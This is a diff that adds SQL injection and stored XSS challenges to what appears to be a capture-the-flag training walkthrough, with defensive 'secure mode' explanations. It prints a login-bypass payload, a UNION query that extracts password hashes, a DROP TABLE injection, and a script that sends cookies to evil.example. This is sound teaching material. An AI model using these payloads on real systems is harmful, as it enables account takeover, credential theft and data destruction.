@@ -49,3 +49,54 @@ Get all six right and the flag appears:
 **`NW{h0v3r_b3f0r3_y0u_cl1ck}`**
 
 **Secure mode:** turns on what a hardened mail system adds automatically: external sender banners, SPF/DKIM/DMARC results, lookalike-domain and Reply-To warnings, link-mismatch tags and risky attachment alerts.
+
+## Challenge 4: SQL Injection
+
+1. Type a single quote `'` as the username and sign in. The app shows a raw SQLite syntax error and the full query:
+
+   ```sql
+   SELECT id, username, role FROM users WHERE username = ''' AND password_hash = '...'
+   ```
+
+   Your input sits inside the quotes and breaks them, so the query is built by string concatenation.
+2. Close the quote yourself, add a condition that's always true, and comment out the rest. Username:
+
+   ```
+   admin' OR 1=1 --
+   ```
+
+   (any password). The WHERE clause becomes true for every row and the app logs you in as the first one, which is the admin `mwilson`. `mwilson' --` also works.
+3. The admin panel shows the flag:
+
+   **`NW{0r_1_3qu4l5_1_f0r3v3r}`**
+
+**Extra credit (parts search):** the search query returns 3 columns, so a UNION with 3 columns pulls data from another table:
+
+```
+' UNION SELECT username, password_hash, role FROM users --
+```
+
+You can also stack a second statement, like `x'; DROP TABLE parts; --`, and the parts table really is gone. Use **Reset database** to rebuild it.
+
+**Secure mode:** both queries use parameterized statements (`?` placeholders). Your input is sent as a bound value, so the quote is just a character and every payload fails. Raw database errors are hidden.
+
+## Challenge 5: Stored Cross-Site Scripting
+
+1. Post `<b>hello</b>`. It shows up bold, so the board inserts posts as raw HTML.
+2. Post a payload that reads the cookie and reports it:
+
+   ```html
+   <img src=x onerror="alert(document.cookie)">
+   ```
+
+   or
+
+   ```html
+   <script>fetch("https://evil.example/?c=" + document.cookie)</script>
+   ```
+
+3. Your own view only leaks Sam's cookie (self-XSS). Click **Have Marcus open the board**. The payload runs in the admin's session, and the attacker log shows his cookie:
+
+   **`NW{c00k13_m0nst3r_xss}`**
+
+**Secure mode:** posts are HTML-escaped before they're inserted, and the page sends a Content Security Policy that only allows scripts with a random nonce. The payload shows up as plain text and nothing runs.
